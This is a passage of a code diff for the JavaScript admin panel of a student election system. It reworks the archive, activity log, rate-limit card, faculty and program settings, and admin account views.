-                    <option value="start_date" ${archiveSort.field==='start_date'?'selected':''}>Sort by: Start Date</option>
-                    <option value="name" ${archiveSort.field==='name'?'selected':''}>Sort by: Name</option>
-                    <option value="department" ${archiveSort.field==='department'?'selected':''}>Sort by: Faculty/Type</option>
-                    <option value="target_school_year" ${archiveSort.field==='target_school_year'?'selected':''}>Sort by: Election School Year</option>
-                </select>
-                <button class="btn btn-secondary btn-sm" onclick="archiveSort.dir = archiveSort.dir==='asc'?'desc':'asc'; renderArchive();">
-                    ${archiveSort.dir === 'asc' ? '↑ Ascending' : '↓ Descending'}
-                </button>
-            </div>
-        `;
-
-        if (!archived.length) {
-            document.getElementById('panel-archive').innerHTML = `
-                ${sortBar}
-                <div class="coming-soon"><div class="cs-icon">🗄</div><h3>Nothing archived yet</h3><p>Ended elections show up here once you archive them from the Elections tab.</p></div>
-            `;
-            return;
-        }
-
-        const cards = archived.map(e => `
-            <div class="election-card">
-                <div class="card-top-row">
-                    <span class="status-large closed"><span class="status-dot"></span>Archived</span>
-                    ${syBadgeHtml(e.target_school_year_label)}
-                    <div class="remaining-time">${fmtDateTime(e.start_date)} – ${fmtDateTime(e.end_date)}</div>
-                </div>
-                <div>
-                    <h2 class="election-title">${escapeHtml(e.name)}</h2>
-                    <div class="election-sub">${e.type === 'SSG' ? 'Supreme Student Government' : 'Department Student Government — ' + escapeHtml(e.department || '')}</div>
-                </div>
-                <div class="card-actions">
-                    <button class="btn btn-secondary" onclick="viewElectionResults(${e.id})">View Results</button>
-                    <button class="btn btn-secondary" onclick="unarchiveElection(${e.id})">Restore</button>
-                </div>
-            </div>
-        `).join('');
-
-        document.getElementById('panel-archive').innerHTML = `${sortBar}<div class="election-cards">${cards}</div>`;
-    } catch (e) {
-        document.getElementById('panel-archive').innerHTML = '<div class="alert alert-error">Could not load the archive.</div>';
-    }
+    if (autoPrint === true) setTimeout(() => { try { win.print(); } catch (error) {} }, 300);
 }
 
 // ------------------------------------------------------------------
@@ -4276,7 +4867,7 @@ function logDayLabel(createdAt){
     const sameDay = (a,b) => a.getFullYear()===b.getFullYear() && a.getMonth()===b.getMonth() && a.getDate()===b.getDate();
     if (sameDay(d, today)) return 'Today';
     if (sameDay(d, yesterday)) return 'Yesterday';
-    return d.toLocaleDateString('en-US', {weekday:'long', month:'short', day:'numeric', year:'numeric'});
+    return `${d.toLocaleDateString('en-US', {weekday:'long'})}, ${formatDisplayDate(d)}`;
 }
 function logTimeOnly(createdAt){
     const d = parseServerTimestamp(createdAt);
@@ -4296,18 +4887,20 @@ async function renderLogs(){
         const res = await fetch(`${LOGS_API}?limit=200`);
         const logs = await res.json();
 
-        // Group into day sections so the log reads like a proper audit
-        // trail (Today / Yesterday / older dates) instead of one long list.
-        let html = '';
-        let currentDay = null;
+        const logGroups = new Map();
         logs.forEach(l => {
             const dayLabel = logDayLabel(l.created_at);
-            if (dayLabel !== currentDay) {
-                html += `<div class="log-day-header">${escapeHtml(dayLabel)}</div>`;
-                currentDay = dayLabel;
-            }
-            html += `<div class="log-item"><span class="log-dot"></span><span class="log-time">${escapeHtml(logTimeOnly(l.created_at))}</span><span class="log-text">${l.admin_username ? `<strong>${escapeHtml(l.admin_username)}</strong> — ` : ''}${escapeHtml(l.action)}</span></div>`;
+            if (!logGroups.has(dayLabel)) logGroups.set(dayLabel, []);
+            logGroups.get(dayLabel).push(l);
         });
+        const html = [...logGroups.entries()].map(([dayLabel, entries]) => `
+            <section class="log-day-group">
+                <header class="log-day-header"><h3>${escapeHtml(dayLabel)}</h3><span>${entries.length} ${entries.length === 1 ? 'event' : 'events'}</span></header>
+                <ol class="audit-trail">
+                    ${entries.map(l => `<li class="log-item"><span class="log-dot"></span><time class="log-time" datetime="${escapeHtml(l.created_at)}">${escapeHtml(logTimeOnly(l.created_at))}</time><span class="log-text">${l.admin_username ? `<strong>${escapeHtml(l.admin_username)}</strong><span>Administrator</span>` : '<strong>System</strong><span>Automated event</span>'}${escapeHtml(formatActivityDates(l.action))}</span></li>`).join('')}
+                </ol>
+            </section>
+        `).join('');
 
                 // Batch A3: fetch the currently-hot throttle buckets for the card
         // above the log (non-critical - a failed fetch just skips the card,
@@ -4319,7 +4912,9 @@ async function renderLogs(){
         } catch (e) { /* card omitted */ }
 
         document.getElementById('panel-logs').innerHTML = `
-            ${throttleHtml}<div class="logs-full">${html || '<div class="coming-soon"><div class="cs-icon">📜</div><h3>No activity yet</h3><p>Actions admins take will show up here.</p></div>'}</div>
+            <div class="register-heading compact"><div><h2>Activity trail</h2><p>A chronological record of election changes, account administration, and maintenance actions.</p></div><div class="activity-heading"><span class="live-dot"></span>Latest 200 events</div></div>
+            ${throttleHtml}
+            <div class="logs-full">${html || '<div class="empty-state"><span class="empty-code">00</span><h3>No activity recorded</h3><p>Administrative actions will appear here as they happen.</p></div>'}</div>
         `;
     } catch (e) {
         document.getElementById('panel-logs').innerHTML = '<div class="alert alert-error">Could not load activity logs.</div>';
@@ -4341,12 +4936,12 @@ function renderThrottleCard(rows){
                 <span class="throttle-id">${escapeHtml(r.identifier)}</span>
             </div>
             <span class="throttle-count">${escapeHtml(String(r.attempts))} attempt(s)</span>
-            <button class="btn btn-sm" onclick="unblockThrottle('${escapeHtml(r.identifier)}')">Unblock</button>
+            <button class="btn btn-secondary btn-sm" onclick="unblockThrottle('${escapeHtml(r.identifier)}')">Release hold</button>
         </div>`).join('');
-    return `<div class="throttle-card">
-        <div class="throttle-head"><h3>Login throttle</h3><p>Buckets that hit the rate limit in the last 5 minutes. Unblock to let them try again immediately.</p></div>
+    return `<section class="throttle-card">
+        <div class="throttle-head"><div><span class="eyebrow">Access protection</span><h3>Rate-limit holds</h3></div><p>These identifiers reached a request limit in the last five minutes. Release a hold only when you recognize the activity.</p></div>
         ${itemHtml}
-    </div>`;
+    </section>`;
 }
 async function unblockThrottle(identifier){
     try {
@@ -4433,18 +5028,8 @@ setInterval(() => {
     }
 }, 60 * 1000);
 
-// ------------------------------------------------------------------
-// SETTINGS PANEL — manage Faculty / School Year / Year Level, which used
-// to be hardcoded arrays in this file. All follow the same shape: text
-// fields update immediately in memory (oninput, no re-render — same fix
-// as the earlier student-form bug where a re-render on every keystroke
-// wiped out other fields), and an explicit Save/Delete/reorder click is
-// what actually talks to the server. Renaming a faculty's CODE (the
-// value actually stored on students/elections) goes through a confirm
-// modal since it bulk-updates existing records — plain display-name-only
-// edits and year-level renames don't need that same warning weight but
-// still bulk-update transparently server-side (see api/settings.php).
-// ------------------------------------------------------------------
+// SETTINGS PANEL — institutional reference data and maintenance.
+// Faculty renames cascade to existing student and election records.
 async function renderSettings(){
     document.getElementById('panel-settings').innerHTML = `
         <div class="skeleton skel-card" style="height:260px;"></div>
@@ -4456,134 +5041,126 @@ async function renderSettings(){
 }
 
 function renderSettingsContent(){
-    const deptRows = settingsData.departments.map((d, i) => `
-        <div class="settings-row">
+    const facultyOptionsHtml = (selectedId = null) => settingsData.departments.map(d => {
+        const value = escapeHtml(String(d.id));
+        const label = escapeHtml(d.name || d.code);
+        const selected = selectedId !== null && String(d.id) === String(selectedId) ? ' selected' : '';
+        return `<option value="${value}"${selected}>${label}</option>`;
+    }).join('');
+    const facultyOptions = facultyOptionsHtml();
+
+    const deptRows = settingsData.departments.map((d, i) => {
+        const editing = departmentEditKey === d.code;
+        return `
+        <div class="settings-row faculty-record${editing ? ' is-editing' : ''}">
             <div class="election-logo-badge">${electionLogoHtml('DSG', d.code)}</div>
-            <input type="file" id="dept_logo_input_${i}" accept="image/*" style="display:none;" onchange="handleDeptLogoUpload(event, '${escapeHtml(d.code)}')">
-            <button class="btn btn-secondary btn-sm" onclick="document.getElementById('dept_logo_input_${i}').click()" title="Upload a logo for this faculty">Logo</button>
-            ${d.logo ? `<button class="btn btn-danger btn-sm" onclick="clearDeptLogo('${escapeHtml(d.code)}')" title="Remove this faculty's logo">✕</button>` : ''}
-            <input type="text" class="name-field" id="dept_name_${i}" value="${escapeHtml(d.name)}" maxlength="150" placeholder="Faculty name">
-            <div class="reorder-btns">
-                <button class="btn btn-secondary btn-sm" ${i===0?'disabled':''} onclick="moveDepartment(${i},-1)" title="Move up">↑</button>
-                <button class="btn btn-secondary btn-sm" ${i===settingsData.departments.length-1?'disabled':''} onclick="moveDepartment(${i},1)" title="Move down">↓</button>
+            <input type="file" id="dept_logo_input_${i}" accept="image/*" style="display:none;" data-department-code="${escapeHtml(d.code)}" onchange="handleDeptLogoUpload(event, this.dataset.departmentCode)">
+            <div class="faculty-record-main">
+                <input type="text" class="name-field" id="dept_name_${i}" value="${escapeHtml(d.name)}" maxlength="150" placeholder="Faculty name" aria-label="Faculty name" ${editing ? '' : 'readonly'} onblur="saveDepartmentRow(${i})" onkeydown="handleDepartmentNameKey(event, ${i})">
             </div>
-            <button class="btn btn-secondary btn-sm" onclick="saveDepartmentRow(${i})">Save</button>
-            <button class="btn btn-danger btn-sm" onclick="deleteDepartmentRow(${i})">Delete</button>
-        </div>
-    `).join('');
+            <div class="faculty-record-actions">
+                <button class="btn btn-secondary btn-sm" onclick="document.getElementById('dept_logo_input_${i}').click()" title="Upload a logo for this faculty">Set logo</button>
+                ${d.logo ? `<button class="btn btn-ghost btn-sm" data-department-code="${escapeHtml(d.code)}" onclick="clearDeptLogo(this.dataset.departmentCode)" title="Remove this faculty's logo">Remove logo</button>` : ''}
+                <button class="btn btn-secondary btn-sm" data-department-edit="${i}" ${editing ? 'disabled' : ''} onclick="startDepartmentEdit(${i})">Edit</button>
+                <button class="btn btn-danger btn-sm" onclick="deleteDepartmentRow(${i})">Delete</button>
+            </div>
+        </div>`;
+    }).join('');
+
+    const programRows = (settingsData.programs || []).map(p => {
+        const editing = programEditId === String(p.id);
+        if (editing) {
+            return `
+            <div class="settings-row program-record is-editing">
+                <div class="program-edit-fields">
+                    <label><span>Program name</span><input type="text" id="program_name_${p.id}" value="${escapeHtml(p.name)}" maxlength="150"></label>
+                    <label><span>Faculty</span><select id="program_faculty_${p.id}">${facultyOptionsHtml(p.department_id)}</select></label>
+                </div>
+                <div class="program-record-actions">
+                    <button class="btn btn-primary btn-sm" ${programSavingId === String(p.id) ? 'disabled' : ''} onclick="saveProgramRow(${p.id})">Save</button>
+                    <button class="btn btn-ghost btn-sm" onclick="cancelProgramEdit()">Cancel</button>
+                </div>
+            </div>`;
+        }
+        return `
+        <div class="settings-row program-record">
+            <div class="program-record-main"><strong>${escapeHtml(p.name)}</strong><span>${escapeHtml(p.faculty_name || 'Faculty not assigned')}</span></div>
+            <div class="program-record-actions">
+                <button class="btn btn-secondary btn-sm" onclick="editProgram(${p.id})">Edit</button>
+                <button class="btn btn-danger btn-sm" data-program-id="${escapeHtml(String(p.id))}" onclick="deleteProgram(this.dataset.programId)">Delete</button>
+            </div>
+        </div>`;
+    }).join('');
 
     const activeSy = schoolYearOptions.find(sy => sy.is_active) || schoolYearOptions[0];
     const schoolYearLabelHtml = activeSy
-        ? `<div class="settings-row"><span class="status-pill active" title="Set automatically from today's date (June &rarr; May)">Current</span><span class="name-field" style="flex:1;">${escapeHtml(activeSy.label)}</span><span class="muted small" style="font-size:.75rem;">Current school year &mdash; set automatically from today's date.</span></div>`
+        ? `<div class="settings-row"><span class="status-pill active" title="Set automatically from today's calendar year">Current</span><span class="name-field" style="flex:1;">${escapeHtml(activeSy.label)}</span><span class="muted small">Current school year &mdash; set automatically from today's date.</span></div>`
         : `<div class="settings-row"><span class="muted small">No school year set yet.</span></div>`;
 
-    const yearLevelLabelHtml = settingsData.year_levels.length
-        ? `<div class="settings-row"><span class="muted small">Year levels are computed automatically from each student's start year (${escapeHtml(settingsData.year_levels.map(y => y.name).join(' · '))}).</span></div>`
-        : `<div class="settings-row"><span class="muted small">No year levels configured.</span></div>`;
-
     document.getElementById('panel-settings').innerHTML = `
-        <div class="card" style="margin-bottom:1.5rem;">
-            <h2 class="section-title">Supreme Student Government (SSG)</h2>
-            <p class="muted" style="margin:-0.5rem 0 1rem;font-size:.82rem;">Shown next to Supreme Student Government (SSG) elections across the site.</p>
-            <div class="logo-upload-row">
-                <div class="election-logo-badge">${electionLogoHtml('SSG', null)}</div>
-                <div style="display:flex;gap:.5rem;flex-wrap:wrap;">
+        <div class="register-heading">
+            <div><h2>Configuration</h2><p>Maintain institutional identity, enrollment rules, data retention, and access to this workspace.</p></div>
+            <div class="activity-heading"><span class="live-dot"></span>Changes are audit logged</div>
+        </div>
+        <div class="settings-grid">
+            <section class="settings-card organization-card">
+                <div class="settings-section-heading"><div><h3>SSG</h3><p>Supreme Student Government identity.</p></div></div>
+                <div class="logo-upload-row">
+                    <div class="election-logo-badge">${electionLogoHtml('SSG', null)}</div>
                     <input type="file" id="ssgLogoInput" accept="image/*" style="display:none;" onchange="handleSsgLogoUpload(event)">
-                    <button class="btn btn-secondary btn-sm" onclick="document.getElementById('ssgLogoInput').click()">${ssgLogo ? 'Change Logo' : 'Upload Logo'}</button>
-                    ${ssgLogo ? `<button class="btn btn-danger btn-sm" onclick="clearSsgLogo()">Remove</button>` : ''}
+                    <div class="organization-logo-main"><strong>Supreme Student Government</strong></div>
+                    <div class="settings-inline-actions organization-logo-actions"><button class="btn btn-secondary btn-sm" onclick="document.getElementById('ssgLogoInput').click()">Set logo</button>${ssgLogo ? `<button class="btn btn-ghost btn-sm" onclick="clearSsgLogo()">Remove</button>` : ''}</div>
                 </div>
-            </div>
-        </div>
+            </section>
 
-        <div class="card" style="margin-bottom:1.5rem;">
-            <h2 class="section-title">Faculties</h2>
-            <p class="muted" style="margin:-0.5rem 0 1rem;font-size:.82rem;">Used for DSG elections and student records. Enter the complete faculty name — renaming updates every existing student and election that uses it.</p>
-            ${deptRows || '<p class="settings-empty">No faculties yet — add one below.</p>'}
-            <div class="settings-add-row">
-                <input type="text" id="newDeptName" placeholder="Faculty name (e.g. Faculty of Information and Communications Technology)" maxlength="150" style="flex:1;min-width:260px;">
-                <button class="btn btn-primary btn-sm" onclick="createDepartment()">+ Add Faculty</button>
-            </div>
-        </div>
+            <section class="settings-card faculty-card">
+                <div class="settings-section-heading"><h3>Faculty directory</h3><p>Used for department elections and student enrollment. Choose Edit, then click outside or press Enter to save.</p><div class="settings-heading-actions"><button class="btn btn-primary btn-sm" onclick="openAddDepartment()"><span class="settings-action-icon" aria-hidden="true"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><path d="M12 5v14M5 12h14"/></svg></span>Add faculty</button></div></div>
+                ${deptRows || '<p class="settings-empty">No faculties configured yet.</p>'}
+                ${departmentAddOpen ? `<div class="settings-add-row settings-add-form">
+                    <input type="text" id="newDeptName" placeholder="Full faculty name" maxlength="150" aria-label="New faculty name">
+                    <button class="btn btn-primary btn-sm" onclick="createDepartment()">Add faculty</button>
+                    <button class="btn btn-ghost btn-sm" onclick="closeAddDepartment()">Cancel</button>
+                </div>` : ''}
+            </section>
 
-        <div class="card" style="margin-bottom:1.5rem;">
-            <h2 class="section-title">School Year</h2>
-            <p class="muted" style="margin:-0.5rem 0 1rem;font-size:.82rem;">Set automatically from today's date (school years run June &rarr; May). Students' Year Levels are computed forward from their start year against this. Elections target the upcoming school year.</p>
-            ${schoolYearLabelHtml}
-        </div>
+            <section class="settings-card programs-card">
+                <div class="settings-section-heading"><h3>Programs</h3><p>Student majors grouped under their faculty. Programs do not change election eligibility.</p><div class="settings-heading-actions"><button class="btn btn-primary btn-sm" onclick="openAddProgram()"><span class="settings-action-icon" aria-hidden="true"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><path d="M12 5v14M5 12h14"/></svg></span>Add program</button></div></div>
+                ${programRows || '<p class="settings-empty">No programs configured yet.</p>'}
+                ${programAddOpen ? `<div class="settings-add-form program-record is-editing">
+                    <div class="program-edit-fields">
+                        <label><span>Faculty</span><select id="newProgramFaculty" aria-label="Program faculty">${facultyOptions}</select></label>
+                        <label><span>Program name</span><input type="text" id="newProgramName" placeholder="e.g. BS Information Technology" maxlength="150" aria-label="New program name"></label>
+                    </div>
+                    <div class="program-record-actions">
+                        <button class="btn btn-primary btn-sm" onclick="createProgram()">Add program</button>
+                        <button class="btn btn-ghost btn-sm" onclick="closeAddProgram()">Cancel</button>
+                    </div>
+                </div>` : ''}
+            </section>
 
-        <div class="card" style="margin-bottom:1.5rem;">
-            <h2 class="section-title">Year Levels</h2>
-            <p class="muted" style="margin:-0.5rem 0 1rem;font-size:.82rem;">Computed automatically per student (1st Year = start year, and so on up to 4 years). Past 4 years, a student's level is set manually via their enrollment status.</p>
-            ${yearLevelLabelHtml}
-        </div>
-    
-        <div class="card" style="margin-bottom:1.5rem;">
-            <h2 class="section-title">Maintenance</h2>
-            <p class="muted" style="margin:-0.5rem 0 1rem;font-size:.82rem;">One-click cleanups for tables that only grow. Each action asks for confirmation and is recorded in the activity log.</p>
-            <div class="maintenance-row">
-                <div class="mt-info"><strong>Vote drafts from closed or archived elections</strong><span class="mt-count" id="mt-drafts-count">...</span></div>
-                <button class="btn btn-secondary btn-sm" onclick="pruneMaintenance('prune_drafts')" title="These drafts can never be submitted any more">Clean up</button>
-            </div>
-            <div class="maintenance-row">
-                <div class="mt-info"><strong>Login attempt rows older than 7 days</strong><span class="mt-count" id="mt-attempts-count">...</span></div>
-                <button class="btn btn-secondary btn-sm" onclick="pruneMaintenance('prune_attempts')" title="Keeps the active 5-minute throttle window intact">Clean up</button>
-            </div>
-            <div class="maintenance-row">
-                <div class="mt-info"><strong>Activity log lines older than one year</strong><span class="mt-count" id="mt-logs-count">...</span></div>
-                <button class="btn btn-secondary btn-sm" onclick="pruneMaintenance('prune_logs')" title="Keeps the current school year's trail">Clean up</button>
-            </div>
-        </div>
-    
-        <div class="card">
-            <h2 class="section-title">Admin accounts</h2>
-            <p class="muted" style="margin:-0.5rem 0 1rem;font-size:.82rem;">Who can sign in to this panel. Adding, resetting, or removing an account is recorded in the activity log.</p>
-            <div id="adminAcctList"><p class="settings-empty">Loading accounts...</p></div>
-            <div class="settings-add-row adminacct-add">
-                <input type="text" id="newAdminUser" placeholder="Username (3-50 chars)" maxlength="50">
-                <input type="email" id="newAdminEmail" placeholder="Email (optional)" maxlength="100">
-                <input type="password" id="newAdminPass" placeholder="Initial password (8+ chars, letters + numbers)" maxlength="128">
-                <button class="btn btn-primary btn-sm" onclick="createAdmin()">+ Add Admin</button>
-            </div>
+            <section class="settings-card calendar-card">
+                <div class="settings-section-heading"><div><h3>Academic calendar</h3><p>School-year timing for enrollment and election records.</p></div></div>
+                <div class="settings-subsection"><h4>Current school year</h4><p>Derived from today's calendar year. During 2026, the current school year is 2026-2027.</p>${schoolYearLabelHtml}</div>
+            </section>
+
+            <section class="settings-card admin-card">
+                <div class="settings-section-heading"><div><h3>Administrator accounts</h3><p>Who can sign in, reset credentials, and manage elections.</p></div></div>
+                <div id="adminAcctList"><p class="settings-empty">Loading accounts...</p></div>
+                <div class="adminacct-add">
+                    <h4>Add an administrator</h4>
+                    <div class="settings-add-row">
+                        <input type="text" id="newAdminUser" placeholder="Username" maxlength="50" aria-label="New administrator username">
+                        <input type="email" id="newAdminEmail" placeholder="Email (optional)" maxlength="100" aria-label="New administrator email">
+                        <input type="password" id="newAdminPass" placeholder="Initial password" maxlength="128" aria-label="New administrator password">
+                        <button class="btn btn-primary btn-sm" onclick="createAdmin()">Add administrator</button>
+                    </div>
+                </div>
+            </section>
         </div>
     `;
-    loadMaintenanceCounts();
     loadAdminAccounts();
 }
 
-// ---------- Maintenance (Batch A4) ----------
-async function loadMaintenanceCounts(){
-    try {
-        const res = await fetch(`${SETTINGS_API}?type=maintenance`);
-        const c = await res.json();
-        document.getElementById('mt-drafts-count').textContent = c.drafts_closed_elections + ' row(s)';
-        document.getElementById('mt-attempts-count').textContent = c.attempts_older_than_7d + ' row(s)';
-        document.getElementById('mt-logs-count').textContent = c.logs_older_than_365d + ' row(s)';
-    } catch (e) { /* counts stay "..." - the actions still work */ }
-}
-async function pruneMaintenance(action){
-    const labels = {
-        prune_drafts: 'Delete vote drafts belonging to closed or archived elections?',
-        prune_attempts: 'Delete login attempt rows older than 7 days?',
-        prune_logs: 'Delete activity log lines older than one year?'
-    };
-    if (!confirm(labels[action] || 'Run this cleanup?')) return;
-    try {
-        const res = await fetch(SETTINGS_API, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ csrf_token: CSRF_TOKEN, type: 'maintenance', action })
-        });
-        const data = await res.json();
-        if (data.success) {
-            showToast(`Cleanup done - ${data.removed} row(s) removed.`, 'success');
-            loadMaintenanceCounts();
-        } else {
-            showToast(data.error || 'Cleanup failed.', 'error');
-        }
-    } catch (e) {
-        showToast('Cleanup failed.', 'error');
-    }
-}
 // ---------- Admin accounts (Batch B1) ----------
 async function loadAdminAccounts(){
     try {
@@ -4595,7 +5172,7 @@ async function loadAdminAccounts(){
             <div class="adminacct-row">
                 <div class="adminacct-info">
                     <strong>${escapeHtml(a.username)}${a.is_me ? '<span class="you-badge">You</span>' : ''}</strong>
-                    <span class="adminacct-meta">${escapeHtml(a.email || 'no email')} &middot; added ${escapeHtml(String(a.created_at || '').slice(0, 10))}${a.last_login ? ' &middot; last login ' + escapeHtml(String(a.last_login).slice(0, 16).replace('T', ' ')) : ' &middot; never logged in'}</span>
+                    <span class="adminacct-meta">${escapeHtml(a.email || 'no email')} &middot; added ${escapeHtml(a.created_at ? formatDisplayDate(parseServerTimestamp(a.created_at)) : '—')}${a.last_login ? ' &middot; last login ' + escapeHtml(fmtDateTime(parseServerTimestamp(a.last_login))) : ' &middot; never logged in'}</span>
                 </div>
                 <button class="btn btn-secondary btn-sm" data-id="${a.id}" data-user="${escapeHtml(a.username)}" data-me="${a.is_me ? 1 : 0}" onclick="changeAdminPassword(this.dataset.id, this.dataset.user, this.dataset.me === '1')">Password</button>
                 ${a.is_me ? '' : `<button class="btn btn-danger btn-sm" data-id="${a.id}" data-user="${escapeHtml(a.username)}" onclick="deleteAdmin(this.dataset.id, this.dataset.user)" title="Remove this admin">Delete</button>`}
@@ -4673,7 +5250,20 @@ async function deleteAdmin(id, username){
         showToast('Could not remove the account.', 'error');
     }
 }
-// ---------- Departments ----------
+// ---------- Faculties and programs ----------
+function openAddDepartment(){
+    if (!departmentAddOpen) {
+        departmentAddOpen = true;
+        renderSettingsContent();
+    }
+    document.getElementById('newDeptName')?.focus();
+}
+
+function closeAddDepartment(){
+    departmentAddOpen = false;
+    renderSettingsContent();
+}
+
 async function createDepartment(){
     const name = document.getElementById('newDeptName').value.trim();
     if (!name) { showToast('Enter a faculty name.', 'warning'); return; }
@@ -4685,6 +5275,7 @@ async function createDepartment(){
         });
         const data = await res.json();
         if (res.ok && data.success) {
+            departmentAddOpen = false;
             addLog(`Added faculty "${name}"`);
             showToast('Faculty added.', 'success');
             await loadSettingsData(true);
@@ -4695,26 +5286,67 @@ async function createDepartment(){
     } catch (e) { showToast('Network error. Please try again.', 'error'); }
 }
 
+function startDepartmentEdit(i){
+    const d = settingsData.departments[i];
+    const input = document.getElementById(`dept_name_${i}`);
+    if (!d || !input) return;
+    departmentEditKey = d.code;
+    input.readOnly = false;
+    input.closest('.faculty-record')?.classList.add('is-editing');
+    document.querySelector(`[data-department-edit="${i}"]`).disabled = true;
+    input.focus();
+    input.select();
+}
+
+function handleDepartmentNameKey(event, i){
+    if (event.key === 'Enter') {
+        event.preventDefault();
+        saveDepartmentRow(i);
+        return;
+    }
+    if (event.key !== 'Escape' || departmentSaving.has(settingsData.departments[i]?.code)) return;
+    event.preventDefault();
+    const d = settingsData.departments[i];
+    const input = document.getElementById(`dept_name_${i}`);
+    if (!d || !input) return;
+    input.value = d.name;
+    input.readOnly = true;
+    departmentEditKey = null;
+    input.closest('.faculty-record')?.classList.remove('is-editing');
+    document.querySelector(`[data-department-edit="${i}"]`).disabled = false;
+    input.blur();
+}
+
 async function saveDepartmentRow(i){
     const d = settingsData.departments[i];
-    const newName = document.getElementById(`dept_name_${i}`).value.trim();
-    if (!newName) { showToast('Faculty name cannot be empty.', 'error'); return; }
+    const input = document.getElementById(`dept_name_${i}`);
+    if (!d || !input || input.readOnly || departmentSaving.has(d.code)) return;
+    const newName = input.value.trim();
+    if (!newName) { showToast('Faculty name cannot be empty.', 'error'); input.focus(); return; }
 
+    departmentSaving.add(d.code);
     const nameChanged = newName !== d.name;
-    if (nameChanged) {
-        const confirmed = await showConfirmModal({
-            title: 'Rename this faculty?',
-            message: `Renaming "${d.name}" to "${newName}" will update every existing student and election currently using "${d.name}" so they use "${newName}" instead. This cannot be undone.`,
-            confirmLabel: 'Rename & Update Records',
-        });
-        if (!confirmed) return;
-    }
-
     try {
+        if (nameChanged) {
+            const confirmed = await showConfirmModal({
+                title: 'Rename this faculty?',
+                message: `Renaming "${d.name}" to "${newName}" will update every existing student and election currently using "${d.name}" so they use "${newName}" instead. This cannot be undone.`,
+                confirmLabel: 'Rename & Update Records',
+            });
+            if (!confirmed) {
+                input.value = d.name;
+                input.readOnly = true;
+                departmentEditKey = null;
+                input.closest('.faculty-record')?.classList.remove('is-editing');
+                document.querySelector(`[data-department-edit="${i}"]`).disabled = false;
+                return;
+            }
+        }
+
         const res = await fetch(SETTINGS_API, {
             method: 'PUT',
             headers: {'Content-Type':'application/json'},
-            body: JSON.stringify({csrf_token: CSRF_TOKEN, type:'department', old_code: d.code, name: newName, sort_order: i})
+            body: JSON.stringify({csrf_token: CSRF_TOKEN, type:'department', old_code: d.code, name: newName})
         });
         const data = await res.json();
         if (res.ok && data.success) {
@@ -4724,8 +5356,10 @@ async function saveDepartmentRow(i){
                 if (data.updated_students) parts.push(`${data.updated_students} student${data.updated_students===1?'':'s'}`);
                 if (data.updated_elections) parts.push(`${data.updated_elections} election${data.updated_elections===1?'':'s'}`);
                 msg = parts.length ? `Renamed — updated ${parts.join(' and ')}.` : 'Renamed.';
-                allStudentsCache = null; // faculty values changed — invalidate so the Students table reflects it
+                allStudentsCache = null;
             }
+            departmentEditKey = null;
+            input.readOnly = true;
             addLog(`Updated faculty "${d.name}"${nameChanged ? ` → renamed to "${newName}"` : ''}`);
             showToast(msg, 'success');
             await loadSettingsData(true);
@@ -4734,13 +5368,14 @@ async function saveDepartmentRow(i){
             showToast(data.error || 'Could not save.', 'error');
         }
     } catch (e) { showToast('Network error. Please try again.', 'error'); }
+    finally { departmentSaving.delete(d.code); }
 }
 
 async function deleteDepartmentRow(i){
     const d = settingsData.departments[i];
     const confirmed = await showConfirmModal({
         title: 'Delete this faculty?',
-        message: `"${escapeHtml(d.code)}" will be permanently removed. This is blocked if any student or election is still using it.`,
+        message: `"${escapeHtml(d.code)}" will be permanently removed. This is blocked while any student, election, candidate, or program still uses it.`,
         confirmLabel: 'Delete Faculty',
     });
     if (!confirmed) return;
@@ -4762,19 +5397,119 @@ async function deleteDepartmentRow(i){
     } catch (e) { showToast('Network error. Please try again.', 'error'); }
 }
 
-async function moveDepartment(i, dir){
-    const arr = settingsData.departments;
-    const j = i + dir;
-    if (j < 0 || j >= arr.length) return;
-    [arr[i], arr[j]] = [arr[j], arr[i]];
+function openAddProgram(){
+    if (!settingsData.departments.length) {
+        showToast('Add a faculty before creating a program.', 'warning');
+        return;
+    }
+    if (!programAddOpen) {
+        programAddOpen = true;
+        renderSettingsContent();
+    }
+    document.getElementById('newProgramName')?.focus();
+}
+
+function closeAddProgram(){
+    programAddOpen = false;
     renderSettingsContent();
+}
+
+async function createProgram(){
+    const facultyId = document.getElementById('newProgramFaculty')?.value;
+    const name = document.getElementById('newProgramName')?.value.trim() || '';
+    const numericFacultyId = Number(facultyId);
+    if (!Number.isSafeInteger(numericFacultyId) || numericFacultyId <= 0) { showToast('Select a faculty.', 'warning'); return; }
+    if (!name) { showToast('Enter a program name.', 'warning'); return; }
     try {
-        await Promise.all(arr.map((d, idx) => fetch(SETTINGS_API, {
+        const res = await fetch(SETTINGS_API, {
+            method: 'POST',
+            headers: {'Content-Type':'application/json'},
+            body: JSON.stringify({csrf_token: CSRF_TOKEN, type:'program', department_id: numericFacultyId, name})
+        });
+        const data = await res.json();
+        if (res.ok && data.success) {
+            programAddOpen = false;
+            addLog(`Added program "${name}"`);
+            showToast('Program added.', 'success');
+            await loadSettingsData(true);
+            renderSettingsContent();
+        } else {
+            showToast(data.error || 'Could not add program.', 'error');
+        }
+    } catch (e) { showToast('Network error. Please try again.', 'error'); }
+}
+
+function editProgram(id){
+    const program = (settingsData.programs || []).find(p => String(p.id) === String(id));
+    if (!program) return;
+    programEditId = String(program.id);
+    renderSettingsContent();
+    document.getElementById(`program_name_${program.id}`)?.focus();
+}
+
+function cancelProgramEdit(){
+    if (programSavingId !== null) return;
+    programEditId = null;
+    renderSettingsContent();
+}
+
+async function saveProgramRow(id){
+    const key = String(id);
+    if (programSavingId === key) return;
+    const program = (settingsData.programs || []).find(p => String(p.id) === key);
+    if (!program) return;
+    const name = document.getElementById(`program_name_${program.id}`)?.value.trim() || '';
+    const departmentId = Number(document.getElementById(`program_faculty_${program.id}`)?.value);
+    if (!name) { showToast('Program name cannot be empty.', 'error'); return; }
+    if (!Number.isSafeInteger(departmentId) || departmentId <= 0) { showToast('Select a faculty.', 'warning'); return; }
+
+    programSavingId = key;
+    try {
+        const res = await fetch(SETTINGS_API, {
             method: 'PUT',
             headers: {'Content-Type':'application/json'},
-            body: JSON.stringify({csrf_token: CSRF_TOKEN, type:'department', old_code: d.code, name: d.name, sort_order: idx})
-        })));
-    } catch (e) { showToast('Could not save the new order.', 'error'); }
+            body: JSON.stringify({csrf_token: CSRF_TOKEN, type:'program', id: Number(program.id), department_id: departmentId, name})
+        });
+        const data = await res.json();
+        if (res.ok && data.success) {
